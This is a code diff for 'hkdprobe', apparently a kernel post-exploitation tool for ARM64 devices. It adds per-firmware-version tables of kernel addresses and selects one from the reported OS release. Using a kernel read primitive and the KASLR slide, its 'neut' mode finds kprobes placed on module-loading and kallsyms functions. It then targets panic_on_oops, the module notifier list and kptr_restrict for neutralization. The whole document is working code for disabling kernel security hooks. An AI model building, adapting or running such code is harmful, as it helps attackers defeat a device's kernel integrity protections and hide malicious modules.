@@ -84,24 +84,81 @@ static unsigned long long kread(unsigned long long a) {
     return v;
 }
 
-static const unsigned long long target_funcs[] = {
-    0xffffffc08017b108ULL, /* load_module */
-    0xffffffc080179e40ULL, /* __arm64_sys_finit_module */
-    0xffffffc080179bb4ULL, /* __arm64_sys_init_module */
-    0xffffffc08017d838ULL, /* complete_formation */
-    0xffffffc08017dc0cULL, /* do_init_module */
-    0xffffffc0801d9c0cULL, /* write_enabled_file_bool */
-    0xffffffc0801d98a4ULL, /* kprobe_seq_start */
-    0xffffffc0801423a4ULL, /* proc_dointvec_minmax_sysadmin */
-    0xffffffc08018127cULL, /* module_sect_read */
-    0xffffffc0801803fcULL, /* modules_open */
-    0xffffffc0801ab764ULL, /* kallsyms_open */
+struct hkd_profile {
+    const char *id;
+    unsigned long long funcs[11];
+    unsigned long long kprobe_table;
+    unsigned long long aggr_pre_handler;
+    unsigned long long panic_on_oops;
+    unsigned long long module_notify_head;
+    unsigned long long kptr_restrict;
 };
-#define NTF (sizeof(target_funcs)/sizeof(target_funcs[0]))
+
+/* 17.2.12.1 (g9219fdbf541a-ab16467006) */
+static const struct hkd_profile PROF_NEW = {
+    "new",
+    {
+        0xffffffc08017b108ULL, /* load_module */
+        0xffffffc080179e40ULL, /* __arm64_sys_finit_module */
+        0xffffffc080179bb4ULL, /* __arm64_sys_init_module */
+        0xffffffc08017d838ULL, /* complete_formation */
+        0xffffffc08017dc0cULL, /* do_init_module */
+        0xffffffc0801d9c0cULL, /* write_enabled_file_bool */
+        0xffffffc0801d98a4ULL, /* kprobe_seq_start */
+        0xffffffc0801423a4ULL, /* proc_dointvec_minmax_sysadmin */
+        0xffffffc08018127cULL, /* module_sect_read */
+        0xffffffc0801803fcULL, /* modules_open */
+        0xffffffc0801ab764ULL, /* kallsyms_open */
+    },
+    0xffffffc08235ebb8ULL, /* kprobe_table */
+    0xffffffc0801d70f8ULL, /* aggr_pre_handler */
+    0xffffffc08214a8b8ULL, /* panic_on_oops */
+    0xffffffc0821cc368ULL, /* module_notify_list.head */
+    0xffffffc08213baf8ULL, /* kptr_restrict */
+};
+
+/* 17.2.11.3 / 16.1.18.6 (g94150e51ff28-ab16242081) */
+static const struct hkd_profile PROF_OLD = {
+    "old",
+    {
+        0xffffffc08017b0ecULL, /* load_module */
+        0xffffffc080179e24ULL, /* __arm64_sys_finit_module */
+        0xffffffc080179b98ULL, /* __arm64_sys_init_module */
+        0xffffffc08017d81cULL, /* complete_formation */
+        0xffffffc08017dbf0ULL, /* do_init_module */
+        0xffffffc0801d9b64ULL, /* write_enabled_file_bool */
+        0xffffffc0801d97fcULL, /* kprobe_seq_start */
+        0xffffffc080142388ULL, /* proc_dointvec_minmax_sysadmin */
+        0xffffffc080181260ULL, /* module_sect_read */
+        0xffffffc0801803e0ULL, /* modules_open */
+        0xffffffc0801ab6bcULL, /* kallsyms_open */
+    },
+    0xffffffc08235ebb8ULL, /* kprobe_table */
+    0xffffffc0801d7050ULL, /* aggr_pre_handler */
+    0xffffffc08214a8b8ULL, /* panic_on_oops */
+    0xffffffc0821cc368ULL, /* module_notify_list.head */
+    0xffffffc08213baf8ULL, /* kptr_restrict */
+};
+
+static const struct hkd_profile *g_prof;
+
+static const struct hkd_profile *select_profile(void) {
+    const char *p = getenv("KPROFILE");
+    if (p && *p)
+        return (!strcmp(p, "old") || !strcmp(p, "17.2.11.3") || !strcmp(p, "16.1.18.6")) ? &PROF_OLD : &PROF_NEW;
+    char rel[256] = "";
+    int fd = open("/proc/sys/kernel/osrelease", O_RDONLY);
+    if (fd >= 0) {
+        int n = (int)read(fd, rel, sizeof(rel) - 1);
+        close(fd);
+        if (n > 0) rel[n] = 0;
+    }
+    return strstr(rel, "g94150e51ff28") ? &PROF_OLD : &PROF_NEW;
+}
 
 static int is_target_func(unsigned long long addr) {
-    for (size_t i = 0; i < NTF; i++)
-        if (addr == target_funcs[i] + slide) return 1;
+    for (size_t i = 0; i < 11; i++)
+        if (addr == g_prof->funcs[i] + slide) return 1;
     return 0;
 }
 
@@ -116,12 +173,13 @@ int main(int argc, char **argv) {
         if (fscanf(sf, "%llx", &slide) != 1) { fprintf(stderr, "bad kslide\n"); return 1; }
         fclose(sf);
     }
-    printf("[hkdprobe] slide=%#llx\n", slide);
+    g_prof = select_profile();
+    printf("[hkdprobe] profile=%s slide=%#llx\n", g_prof->id, slide);
 
     if (argc >= 2 && !strcmp(argv[1], "neut")) {
         int all = (argc >= 3 && !strcmp(argv[2], "--all"));
-        unsigned long long kt = 0xffffffc08235ebb8ULL + slide;
-        unsigned long long aggr_pre = 0xffffffc0801d70f8ULL + slide;
+        unsigned long long kt = g_prof->kprobe_table + slide;
+        unsigned long long aggr_pre = g_prof->aggr_pre_handler + slide;
         unsigned long long ba[64], bv[64];
         for (int i = 0; i < 64; i++) ba[i] = kt + i * 8;
         if (kread_multi(ba, bv, 64)) { printf("ERR bucket read\n"); return 1; }
@@ -155,9 +213,9 @@ int main(int argc, char **argv) {
             }
         }
         /* always-neutralize extras: panic_on_oops FIRST (falls before guard writes fault) */
-        targets[nt++] = 0xffffffc08214a8b8ULL + slide; /* panic_on_oops */
-        targets[nt++] = 0xffffffc0821cc368ULL + slide; /* module_notify_list.head */
-        targets[nt++] = 0xffffffc08213baf8ULL + slide; /* kptr_restrict */
+        targets[nt++] = g_prof->panic_on_oops + slide; /* panic_on_oops */
+        targets[nt++] = g_prof->module_notify_head + slide; /* module_notify_list.head */
+        targets[nt++] = g_prof->kptr_restrict + slide; /* kptr_restrict */
         printf("NEUT=");
         for (int i = 0; i < nt; i++) printf("%s%llx", i ? "," : "", targets[i]);
         printf("\n");
